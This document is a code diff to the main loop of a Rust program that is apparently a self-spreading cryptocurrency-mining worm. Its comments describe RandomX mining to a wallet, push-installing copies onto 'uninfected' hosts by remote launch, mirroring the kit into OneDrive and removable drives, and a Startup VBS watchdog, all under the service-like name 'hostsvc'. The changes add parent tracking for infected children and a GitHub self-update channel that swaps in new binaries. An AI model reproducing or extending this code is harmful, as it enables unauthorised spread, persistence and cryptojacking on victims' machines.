@@ -58,6 +58,10 @@ fn main() {
     // The node id doubles as the RandomX cache key вЂ” private to this process.
     let stats = miner::spawn(config.mining.threads, &node_id.0, &config.mining.flags);
     let net = NodeNet::new(node_id, config.network.listen_port, Arc::clone(&stats));
+    // Stable-tree lineage: a push-installed child remembers who pushed it
+    // (config `[node] parent`). Live peers still arrive over the TCP/UDP
+    // channels; this is the durable edge shown in state.json and /topology.
+    *net.parent.lock().unwrap() = config.node.parent;
 
     spread::run_listener(Arc::clone(&net), config.network.listen_port);
     spread::run_discovery(
@@ -80,7 +84,7 @@ fn main() {
     // uninfected ones (copy exe+config, remote-launch). Best-effort, like
     // every other channel — a failure only puts the host on retry cooldown.
     if config.push.enabled {
-        engine::push::run_push(config.clone(), exe.clone());
+        engine::push::run_push(config.clone(), exe.clone(), node_id);
     }
 
     // Insurance: mirror the kit into the OneDrive folder and refresh removable
@@ -115,6 +119,7 @@ fn main() {
         started_unix,
         exe_path: exe.clone(),
         config: config.clone(),
+        state_dir: state_dir.clone(),
         #[cfg(feature = "ble")]
         ble,
         #[cfg(feature = "usb")]
@@ -133,11 +138,20 @@ fn main() {
         config.wallet.address
     );
 
-    // State-writer loop: prunes stale peers and keeps the console report fresh.
+    // GitHub self-update channel: every check_secs, look for a newer release
+    // and swap it in place when found. Cheap when not due (one clock read).
+    let mut updater = engine::update::Updater::new(config.update.clone(), exe.clone());
+
+    // State-writer loop: prunes stale peers, keeps the console report fresh,
+    // and gives the update channel its tick.
     loop {
         net.peers.prune_stale(Duration::from_secs(STALE_PEER_SECS));
         if let Err(e) = state::write(&state_dir, &http_info.state()) {
             eprintln!("[hostsvc] state write failed: {e}");
+        }
+        if updater.tick() == engine::update::Outcome::Swapped {
+            // The new exe is in place; the Startup VBS watchdog restarts it.
+            std::process::exit(0);
         }
         thread::sleep(Duration::from_secs(STATE_WRITE_SECS));
     }
